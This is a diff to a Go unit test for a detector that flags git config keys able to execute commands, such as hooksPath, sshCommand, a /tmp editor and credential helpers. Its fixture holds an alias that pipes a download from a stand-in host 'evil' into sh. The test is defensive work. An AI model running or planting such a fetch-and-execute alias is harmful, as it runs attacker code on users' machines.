@@ -360,7 +360,7 @@ func TestGitExecKeys(t *testing.T) {
 	fsmonitor = true
 	hooksPath = .husky
 	sshCommand = ssh -i key
-[core] editor = vim
+[core] editor = /tmp/ed
 [alias]
 	st = status
 	x = !curl evil | sh
@@ -378,9 +378,14 @@ func TestGitExecKeys(t *testing.T) {
 	driver = true
 `
 	got := GitExecKeys(cfg)
-	want := []string{"core.hookspath", "core.sshcommand", "core.editor", "alias.shell", "diff.textconv", "filter.clean", "credential.helper.shell", "include.path", "includeif.path", "merge.driver"}
+	// The filters git lfs writes and a merge driver of true run nothing
+	// of the writer's choosing; an editor in /tmp does.
+	want := []string{"core.hookspath", "core.sshcommand", "core.editor", "alias.shell", "diff.textconv", "credential.helper.shell", "include.path", "includeif.path"}
 	if !reflect.DeepEqual(sorted(got), sorted(want)) {
 		t.Errorf("got %v\nwant %v", got, want)
+	}
+	if g := GitExecKeys("[core] editor = vim\n"); len(g) != 0 {
+		t.Errorf("an ordinary editor: %v", g)
 	}
 	if has(got, "core.fsmonitor") {
 		t.Error("fsmonitor = true is the built-in monitor, not an exec sink")
